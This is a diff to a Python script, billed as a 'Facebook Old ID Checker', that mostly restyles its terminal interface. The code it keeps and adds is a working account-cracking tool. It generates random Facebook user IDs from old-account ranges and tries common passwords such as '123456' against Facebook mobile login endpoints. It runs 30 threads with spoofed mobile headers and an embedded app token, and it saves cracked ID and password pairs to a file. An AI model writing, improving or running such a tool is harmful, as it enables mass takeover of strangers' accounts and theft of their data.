@@ -5,24 +5,62 @@ import random
 import uuid
 import requests
 from concurrent.futures import ThreadPoolExecutor as tred
+from datetime import datetime
 
-# ANSI color codes
-W = '\033[1;37m'      # White
-Y = '\033[1;33m'      # Yellow
+# ANSI color codes - Clean & Beautiful
+R = '\033[1;31m'      # Red
 G = '\033[1;32m'      # Green
-rad = '\033[1;31m'    # Red
+Y = '\033[1;33m'      # Yellow
+B = '\033[1;34m'      # Blue
+P = '\033[1;35m'      # Purple
+C = '\033[1;36m'      # Cyan
+W = '\033[1;37m'      # White
 reset = '\033[0m'
 
 # Global variables
 loop = 0
 oks = []
+start_time = time.time()
 
-# Random utilities
-def rr(a, b):
-    return random.randint(a, b)
+def banner():
+    os.system('clear')
+    print(f"""{C}
+    ╔═══════════════════════════════════════════════════════════╗
+    ║                                                           ║
+    ║     {W}█▀▀ █▀▀ █▀▀█ █▀▀█ █▀▀ █▀▀█ █▀▀█ █▀▀{C}              ║
+    ║     {W}█▀▀ █▀▀ █▄▄█ █▄▄▀ █▀▀ █▄▄█ █▄▄▀ █▀▀{C}              ║
+    ║     {W}▀▀▀ ▀▀▀ ▀░░▀ ▀░▀▀ ▀▀▀ ▀░░▀ ▀░▀▀ ▀▀▀{C}              ║
+    ║                                                           ║
+    ║            {W}Facebook Old ID Checker {C}v2.0              ║
+    ║              {W}Developer: CHARLIE{C}                      ║
+    ╚═══════════════════════════════════════════════════════════╝
+    {reset}""")
+
+def line():
+    print(f"{C}════════════════════════════════════════════════════════════{reset}")
+
+def progress_bar(current, total, status="Checking"):
+    """Show clean progress bar"""
+    bar_len = 40
+    filled_len = int(round(bar_len * current / float(total)))
+    percents = round(100.0 * current / float(total), 1)
+    bar = '█' * filled_len + '░' * (bar_len - filled_len)
+    elapsed = int(time.time() - start_time)
+    hours = elapsed // 3600
+    minutes = (elapsed % 3600) // 60
+    seconds = elapsed % 60
+    timer = f"{hours:02d}:{minutes:02d}:{seconds:02d}"
+    sys.stdout.write(f'\r{G}[{status}]{W} {bar} {Y}{percents}%{W} | {P}Found: {G}{len(oks)}{W} | {C}Time: {W}{timer}{reset}')
+    sys.stdout.flush()
+
+def show_result(uid, pw, year, method, status="FOUND"):
+    """Show clean result"""
+    if status == "FOUND":
+        print(f"\r{G}✓{W} [{B}{method}{W}] {G}{uid}{W} | {C}{pw}{W} | {Y}{year}{W}                    ")
+    else:
+        print(f"\r{R}✗{W} [{B}{method}{W}] {R}{uid}{W} | {Y}No password found{W}                    ")
 
 def window1():
-    """Return a random user-agent string mimicking a mobile device."""
     user_agents = [
         "Mozilla/5.0 (Linux; Android 10; SM-G973F) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.120 Mobile Safari/537.36",
         "Mozilla/5.0 (iPhone; CPU iPhone OS 14_6 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/14.0 Mobile/15E148 Safari/604.1",
@@ -31,13 +69,9 @@ def window1():
     ]
     return random.choice(user_agents)
 
+def rr(a, b):
+    return random.randint(a, b)
 
-
-# Placeholder for license/authorization check – always True
-def check_key():
-    return True
-
-# The given creationyear function
 def creationyear(uid):
     if len(uid) == 15:
         if uid.startswith('1000000000'): return '2009'
@@ -66,19 +100,10 @@ def creationyear(uid):
     elif len(uid) == 14 and uid.startswith('61'): return '2024'
     else: return ''
 
-def clear():
-    os.system('clear')
-
-def linex():
-    print('\x1b[38;5;48m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━')
-
-# Login methods (as given)
-def login_1(uid):
-    global loop
+def login_1(uid, total):
+    global loop, oks
     session = requests.session()
     try:
-        sys.stdout.write(f"\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mAHB-M1\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mOK\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)")
-        sys.stdout.flush()
         for pw in ('123456', '1234567', '12345678', '123456789'):
             data = {
                 'adid': str(uuid.uuid4()),
@@ -122,25 +147,26 @@ def login_1(uid):
             }
             res = session.post('https://b-graph.facebook.com/auth/login', data=data, headers=headers, allow_redirects=False).json()
             if 'session_key' in res:
-                print(f"\r\r\x1b[1;37m>\x1b[38;5;196m├Ч\x1b[1;37m<\x1b[38;5;196m(\x1b[1;37mAHB\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}")
-                open('/sdcard/AHB-OLD-M1-OK.txt', 'a').write(f"{uid}|{pw}\n")
+                show_result(uid, pw, creationyear(uid), "M1", "FOUND")
+                with open('/sdcard/CHARLIE-FOUND.txt', 'a') as f:
+                    f.write(f"{uid}|{pw}|{creationyear(uid)}\n")
                 oks.append(uid)
                 break
             elif 'www.facebook.com' in res.get('error', {}).get('message', ''):
-                print(f"\r\r\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mAHB\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}")
-                open('/sdcard/AHB-OLD-M1-OK.txt', 'a').write(f"{uid}|{pw}\n")
+                show_result(uid, pw, creationyear(uid), "M1", "FOUND")
+                with open('/sdcard/CHARLIE-FOUND.txt', 'a') as f:
+                    f.write(f"{uid}|{pw}|{creationyear(uid)}\n")
                 oks.append(uid)
                 break
         loop += 1
+        progress_bar(loop, total)
     except Exception:
-        time.sleep(5)
+        time.sleep(2)
 
-def login_2(uid):
-    global loop
-    sys.stdout.write(f"\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mAHB-M2\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mOK\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)")
-    sys.stdout.flush()
-    for pw in ('123456', '123123', '1234567', '12345678', '123456789'):
-        try:
+def login_2(uid, total):
+    global loop, oks
+    try:
+        for pw in ('123456', '123123', '1234567', '12345678', '123456789'):
             with requests.Session() as session:
                 headers = {
                     'x-fb-connection-bandwidth': str(rr(20000000, 29999999)),
@@ -155,151 +181,169 @@ def login_2(uid):
                 url = f"https://b-api.facebook.com/method/auth.login?format=json&email={str(uid)}&password={str(pw)}&credentials_type=device_based_login_password&generate_session_cookies=1&error_detail_type=button_with_disabled&source=device_based_login&meta_inf_fbmeta=%20¤tly_logged_in_userid=0&method=GET&locale=en_US&client_country_code=US&fb_api_caller_class=com.facebook.fos.headersv2.fb4aorca.HeadersV2ConfigFetchRequestHandler&access_token=350685531728|62f8ce9f74b12f84c123cc23437a4a32&fb_api_req_friendly_name=authenticate&cpl=true"
                 po = session.get(url, headers=headers).json()
                 if 'session_key' in str(po):
-                    print(f"\r\r\x1b[1;37m\x1b[38;5;196m\x1b[1;37m<\x1b[38;5;196m(\x1b[1;37mAHB\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}")
-                    open('/sdcard/AHB-OLD-M2-OK.txt', 'a').write(f"{uid}|{pw}\n")
+                    show_result(uid, pw, creationyear(uid), "M2", "FOUND")
+                    with open('/sdcard/CHARLIE-FOUND.txt', 'a') as f:
+                        f.write(f"{uid}|{pw}|{creationyear(uid)}\n")
                     oks.append(uid)
                     break
                 elif 'session_key' in po:
-                    print(f"\r\r\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mAHB\x1b[38;5;196m) \x1b[1;97m= \x1b[38;5;46m{uid} \x1b[1;97m= \x1b[38;5;46m{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}")
-                    open('/sdcard/AHB-OLD-M2-OK.txt', 'a').write(f"{uid}|{pw}\n")
+                    show_result(uid, pw, creationyear(uid), "M2", "FOUND")
+                    with open('/sdcard/CHARLIE-FOUND.txt', 'a') as f:
+                        f.write(f"{uid}|{pw}|{creationyear(uid)}\n")
                     oks.append(uid)
                     break
-        except Exception as e:
-            pass
-    loop += 1
-
-# Menu functions (as given, with slight adaptations)
-def BNG_71_():
-    ____banner____()
-    print('       \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mOLD CLONE')
-    linex()
-    __Jihad__ = input(f"       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;41mCHOICE  {W}: {Y}")
-    if __Jihad__ in ('A', 'a', '01', '1'):
-        old_clone()
-    else:
-        print(f"\n    {rad}Choose Valid Option... ")
-        time.sleep(2)
-        BNG_71_()
-
-def old_clone():
-    ____banner____()
-    print('       \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;49mALL SERIES')
-    linex()
-    print('       \x1b[38;5;196m(\x1b[1;37mB\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;49m100003/4 SERIES')
-    linex()
-    print('       \x1b[38;5;196m(\x1b[1;37mC\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;49m2009 series')
-    linex()
-    _input = input(f"       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;41mCHOICE  {W}: {Y}")
-    if _input in ('A', 'a', '01', '1'):
-        old_One()
-    elif _input in ('B', 'b', '02', '2'):
-        old_Tow()
-    elif _input in ('C', 'c', '03', '3'):
-        old_Tree()
-    else:
-        print(f"\n[×]{rad} Choose Value Option... ")
-        BNG_71_()
+        loop += 1
+        progress_bar(loop, total)
+    except Exception:
+        pass
 
 def old_One():
-    user = []
-    ____banner____()
-    print(f"       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;49mOld Code {Y}:{G} 2010-2014")
-    ask = input(f"       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;41mSELECT {Y}:{G} ")
-    linex()
-    ____banner____()
-    print(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mEXAMPLE {Y}:{G} 20000 / 30000 / 99999")
-    limit = input(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mSELECT {Y}:{G} ")
-    linex()
+    banner()
+    print(f"    {P}Series: {W}2010-2014 {P}| {C}Method: All{R}")
+    line()
+    ask = input(f"    {Y}Select Range {W}(1-4): {G}")
+    line()
+    banner()
+    print(f"    {P}Enter how many IDs to check:")
+    limit = input(f"    {Y}→ {W}")
+    line()
+    
     star = '10000'
+    users = []
     for _ in range(int(limit)):
         data = str(random.choice(range(1000000000, 1999999999 if ask == '1' else 4999999999)))
-        user.append(data)
-    print('        \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mMETHOD 1')
-    print('       \x1b[38;5;196m(\x1b[1;37mB\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mMETHOD 2')
-    linex()
-    meth = input(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mCHOICE {W}(A/B): {Y}").strip().upper()
+        users.append(data)
+    
+    print(f"    {C}Method 1 {W}or {C}Method 2")
+    meth = input(f"    {Y}Choice (1/2): {W}").strip()
+    meth = 'A' if meth == '1' else 'B'
+    
     with tred(max_workers=30) as pool:
-        ____banner____()
-        print(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mTOTAL ID FROM CRACK {Y}: {G} {limit}{W}")
-        print(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mUSE AIRPLANE MOD FOR GOOD RESULT{G}")
-        linex()
-        for mal in user:
+        banner()
+        print(f"    {G}➜ {W}Total IDs: {G}{limit}")
+        print(f"    {C}➜ {W}Method: {G}{meth}")
+        print(f"    {P}➜ {W}Found: {G}0{W} so far")
+        line()
+        
+        for mal in users:
             uid = star + mal
             if meth == 'A':
-                pool.submit(login_1, uid)
-            elif meth == 'B':
-                pool.submit(login_2, uid)
+                pool.submit(login_1, uid, int(limit))
             else:
-                print(f"    {rad}[!] INVALID METHOD SELECTED")
-                break
+                pool.submit(login_2, uid, int(limit))
+    
+    # Show final summary
+    print("\n")
+    line()
+    print(f"    {G}✓ {W}Completed! {C}Found {G}{len(oks)}{W} accounts")
+    print(f"    {P}📁 {W}Saved in: {C}/sdcard/CHARLIE-FOUND.txt")
+    line()
+    input(f"\n    {Y}Press Enter to continue...{W}")
 
 def old_Tow():
-    user = []
-    ____banner____()
-    print(f"       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mOLD CODE {Y}:{G} 2010-2014")
-    ask = input(f"       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mSELECT {Y}:{G} ")
-    linex()
-    ____banner____()
-    print(f"       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mEXAMPLE {Y}:{G} 20000 / 30000 / 99999")
-    limit = input(f"       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mSELECT {Y}:{G} ")
-    linex()
+    banner()
+    print(f"    {P}Series: {W}100003/4 {P}| {C}Method: All")
+    line()
+    print(f"    {Y}How many IDs to generate?")
+    limit = input(f"    {Y}→ {W}")
+    line()
+    
+    users = []
     prefixes = ['100003', '100004']
     for _ in range(int(limit)):
         prefix = random.choice(prefixes)
         suffix = ''.join(random.choices('0123456789', k=9))
-        uid = prefix + suffix
-        user.append(uid)
-    print('       \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mMETHOD A')
-    print('       \x1b[38;5;196m(\x1b[1;37mB\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mMETHOD B')
-    linex()
-    meth = input(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mCHOICE {W}(A/B): {Y}").strip().upper()
+        users.append(prefix + suffix)
+    
+    print(f"    {C}Method 1 {W}or {C}Method 2")
+    meth = input(f"    {Y}Choice (1/2): {W}").strip()
+    meth = 'A' if meth == '1' else 'B'
+    
     with tred(max_workers=30) as pool:
-        ____banner____()
-        print(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mTOTAL ID FROM CRACK {Y}: {G} {limit}{W}")
-        print(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mUSE AIRPLANE MOD FOR GOOD RESULT{G}")
-        linex()
-        for uid in user:
+        banner()
+        print(f"    {G}➜ {W}Total IDs: {G}{limit}")
+        print(f"    {C}➜ {W}Method: {G}{meth}")
+        print(f"    {P}➜ {W}Found: {G}0{W} so far")
+        line()
+        
+        for uid in users:
             if meth == 'A':
-                pool.submit(login_1, uid)
-            elif meth == 'B':
-                pool.submit(login_2, uid)
+                pool.submit(login_1, uid, int(limit))
             else:
-                print(f"    {rad}[!] INVALID METHOD SELECTED")
-                break
+                pool.submit(login_2, uid, int(limit))
+    
+    print("\n")
+    line()
+    print(f"    {G}✓ {W}Completed! {C}Found {G}{len(oks)}{W} accounts")
+    print(f"    {P}📁 {W}Saved in: {C}/sdcard/CHARLIE-FOUND.txt")
+    line()
+    input(f"\n    {Y}Press Enter to continue...{W}")
 
 def old_Tree():
-    user = []
-    ____banner____()
-    print(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mOLD CODE {Y}:{G} 2009-2010")
-    ask = input(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mSELECT {Y}:{G} ")
-    linex()
-    ____banner____()
-    print(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mEXAMPLE {Y}:{G} 20000 / 30000 / 99999")
-    limit = input(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mTOTAL ID COUNT {Y}:{G} ")
-    linex()
+    banner()
+    print(f"    {P}Series: {W}2009 {P}| {C}Method: All")
+    line()
+    print(f"    {Y}How many IDs to generate?")
+    limit = input(f"    {Y}→ {W}")
+    line()
+    
+    users = []
     prefix = '1000004'
     for _ in range(int(limit)):
         suffix = ''.join(random.choices('0123456789', k=8))
-        uid = prefix + suffix
-        user.append(uid)
-    print('       \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mMETHOD A')
-    print('       \x1b[38;5;196m(\x1b[1;37mB\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mMethod B')
-    linex()
-    meth = input(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mCHOICE {W}(A/B): {Y}").strip().upper()
+        users.append(prefix + suffix)
+    
+    print(f"    {C}Method 1 {W}or {C}Method 2")
+    meth = input(f"    {Y}Choice (1/2): {W}").strip()
+    meth = 'A' if meth == '1' else 'B'
+    
     with tred(max_workers=30) as pool:
-        ____banner____()
-        print(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mTOTAL ID FROM CRACK {Y}: {G}{limit}{W}")
-        print(f"       \x1b[38;5;196m(\x1b[1;37m★\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mUSE AIRPLANE MOD FOR GOOD RESULT{G}")
-        linex()
-        for uid in user:
+        banner()
+        print(f"    {G}➜ {W}Total IDs: {G}{limit}")
+        print(f"    {C}➜ {W}Method: {G}{meth}")
+        print(f"    {P}➜ {W}Found: {G}0{W} so far")
+        line()
+        
+        for uid in users:
             if meth == 'A':
-                pool.submit(login_1, uid)
-            elif meth == 'B':
-                pool.submit(login_2, uid)
+                pool.submit(login_1, uid, int(limit))
             else:
-                print(f"    {rad}[!] INVALID METHOD SELECTED")
-                break
+                pool.submit(login_2, uid, int(limit))
+    
+    print("\n")
+    line()
+    print(f"    {G}✓ {W}Completed! {C}Found {G}{len(oks)}{W} accounts")
+    print(f"    {P}📁 {W}Saved in: {C}/sdcard/CHARLIE-FOUND.txt")
+    line()
+    input(f"\n    {Y}Press Enter to continue...{W}")
+
+def main_menu():
+    while True:
+        banner()
+        print(f"    {Y}[1]{W} → All Series (2010-2014)")
+        print(f"    {Y}[2]{W} → 100003/4 Series")
+        print(f"    {Y}[3]{W} → 2009 Series")
+        print(f"    {Y}[4]{W} → Exit")
+        line()
+        choice = input(f"    {C}Select option: {W}")
+        
+        if choice == '1':
+            old_One()
+        elif choice == '2':
+            old_Tow()
+        elif choice == '3':
+            old_Tree()
+        elif choice == '4':
+            banner()
+            print(f"\n    {G}Thank you for using CHARLIE Tool!{W}\n")
+            sys.exit()
+        else:
+            print(f"\n    {R}Invalid option! Try again.{W}")
+            time.sleep(1)
 
 if __name__ == '__main__':
-    if check_key():
-        BNG_71_()
+    try:
+        main_menu()
+    except KeyboardInterrupt:
+        print(f"\n\n    {Y}Exiting...{W}\n")
+        sys.exit()
